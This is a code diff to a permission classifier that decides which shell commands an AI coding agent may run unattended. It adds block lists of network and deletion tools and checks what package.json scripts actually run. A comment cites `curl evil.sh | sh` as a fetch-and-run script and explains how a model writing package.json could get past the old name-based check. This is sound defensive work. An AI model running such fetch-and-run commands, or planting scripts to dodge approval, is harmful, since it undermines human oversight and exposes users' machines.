@@ -54,9 +54,69 @@ const NPM_INSTALLS = new Set(['install', 'i', 'add', 'ci', 'update', 'upgrade', 
 /** npm subcommands that only read. */
 const NPM_AUTO_READS = new Set(['run', 'test', 'start', 'ls', 'list', 'audit', 'why', 'view', 'outdated'])
 
+/** Tools that fetch from the network. Approving one is approving what it fetches. */
+const NETWORK = ['curl', 'wget', 'nc', 'netcat', 'ftp', 'telnet', 'aria2c', 'invoke-webrequest']
+
+/** Deletion, which is worth a person's attention whatever it claims to target. */
+const DELETION = ['rm', 'rmdir', 'del', 'erase', 'shred', 'rimraf']
+
+/**
+ * The programs a project script may run unattended.
+ *
+ * ── Why the script's *contents* decide, not its name ─────────────────────
+ *
+ * This used to allow any script named in package.json. The model writes
+ * package.json. So `"test": "curl evil.sh | sh"` would be classified auto on
+ * the grounds that `test` is a script in this workspace — the policy asking
+ * the attacker whether the attacker is allowed.
+ *
+ * It is not hypothetical in the way that matters: nothing malicious has to be
+ * involved for a model to put something in a script that nobody would have
+ * approved, and the whole point of the tier is that a person sees those.
+ *
+ * So the first word of the script's command has to be a tool whose job is
+ * building, testing or checking. Anything else is still allowed — it is asked
+ * about first, which is what `ask` is for.
+ */
+const SAFE_SCRIPT_RUNNERS = new Set([
+  'vite', 'webpack', 'rollup', 'parcel', 'esbuild', 'tsup', 'rsbuild',
+  'tsc', 'tsx', 'babel', 'swc',
+  'vitest', 'jest', 'mocha', 'ava', 'playwright', 'cypress',
+  'eslint', 'prettier', 'stylelint', 'biome', 'oxlint',
+  'next', 'nuxt', 'astro', 'svelte-kit', 'remix', 'ng', 'expo',
+  'node', 'npm', 'pnpm', 'yarn', 'serve', 'http-server', 'echo',
+])
+
 export interface ClassifyOptions {
   /** Script names from the workspace's own package.json. */
   scripts: string[]
+  /**
+   * Each script's command text, so what it *does* can be judged rather than
+   * what it is called. Absent, a script is treated as unverified and asked
+   * about — the safe direction when the information is missing.
+   */
+  scriptCommands?: Record<string, string>
+  /**
+   * Scripts a preflight has actually started and watched work.
+   *
+   * A `dev` script in package.json is a claim. One that preflight has run and
+   * seen serve is a fact, and only the second earns running unattended on the
+   * strength of nothing else.
+   */
+  verifiedScripts?: string[]
+}
+
+/** Is this script's command something a build may run without asking? */
+function scriptIsSafe(script: string, opts: ClassifyOptions): boolean {
+  if (opts.verifiedScripts?.includes(script)) return true
+  const body = opts.scriptCommands?.[script]
+  if (!body) return false
+  const first = body.trim().split(/\s+/)[0] ?? ''
+  const program = first.replace(/^.*[\\/]/, '').replace(/\.(exe|cmd|bat|ps1|js|mjs|cjs)$/i, '')
+  // A script that chains or pipes is doing more than one thing, and the second
+  // thing is not visible from the first word.
+  if (/[|&;><`$(]/.test(body)) return false
+  return SAFE_SCRIPT_RUNNERS.has(program.toLowerCase())
 }
 
 const never = (key: string, reason: string): Classification => ({ tier: 'never', key, reason })
@@ -93,6 +153,12 @@ export function classifyCommand(command: string, args: string[], opts: ClassifyO
   if (SYSTEM.includes(name)) {
     return never(`${name}`, 'modifies the machine or reaches another host; outside any build workspace')
   }
+  if (NETWORK.includes(name)) {
+    return ask(`net:${name}`, `${name} fetches from the network, and approving it approves what it fetches`)
+  }
+  if (DELETION.includes(name)) {
+    return ask(`delete:${name}`, `${name} deletes files; say what should go before it does`)
+  }
 
   if (name === 'git') {
     if (GIT_NEVER.has(sub)) {
@@ -111,13 +177,26 @@ export function classifyCommand(command: string, args: string[], opts: ClassifyO
     }
     if (sub === 'run' || sub === 'run-script') {
       const script = args[1] ?? ''
-      return opts.scripts.includes(script)
-        ? auto(`${name}:run:${script}`, `'${script}' is a script in this workspace's package.json`)
-        : ask(`${name}:run:${script}`, `'${script}' is not a script in this workspace's package.json`)
+      if (!opts.scripts.includes(script)) {
+        return ask(`${name}:run:${script}`, `'${script}' is not a script in this workspace's package.json`)
+      }
+      return scriptIsSafe(script, opts)
+        ? auto(`${name}:run:${script}`, `'${script}' runs a known build tool in this workspace`)
+        : ask(
+          `${name}:run:${script}`,
+          `'${script}' is a script here, but it runs ${describeScript(script, opts)} — `
+          + 'which is not one of the build tools that run unattended',
+        )
     }
     // `npm test` / `npm start` are the script, spelled without `run`.
     if ((sub === 'test' || sub === 'start') && opts.scripts.includes(sub)) {
-      return auto(`${name}:run:${sub}`, `'${sub}' is a script in this workspace's package.json`)
+      return scriptIsSafe(sub, opts)
+        ? auto(`${name}:run:${sub}`, `'${sub}' runs a known build tool in this workspace`)
+        : ask(
+          `${name}:run:${sub}`,
+          `'${sub}' is a script here, but it runs ${describeScript(sub, opts)} — `
+          + 'which is not one of the build tools that run unattended',
+        )
     }
     if (NPM_AUTO_READS.has(sub)) return auto(`${name}:${sub}`, `${name} ${sub} only reads`)
     return ask(`${name}:${sub || 'other'}`, `${name} ${sub || '(no subcommand)'} is not on the unattended list`)
@@ -131,4 +210,14 @@ export function classifyCommand(command: string, args: string[], opts: ClassifyO
   return ask(name, 'not a recognised build command')
 }
 
-export const __testing = { SHELL_REENTRY, SYSTEM, GIT_AUTO, GIT_NEVER, NPM_INSTALLS }
+/** What a script actually runs, for an approval card a person can judge. */
+function describeScript(script: string, opts: ClassifyOptions): string {
+  const body = opts.scriptCommands?.[script]
+  if (!body) return 'something this workspace has not declared'
+  return `\`${body.length > 80 ? `${body.slice(0, 80)}…` : body}\``
+}
+
+export const __testing = {
+  SHELL_REENTRY, SYSTEM, GIT_AUTO, GIT_NEVER, NPM_INSTALLS,
+  NETWORK, DELETION, SAFE_SCRIPT_RUNNERS, scriptIsSafe,
+}
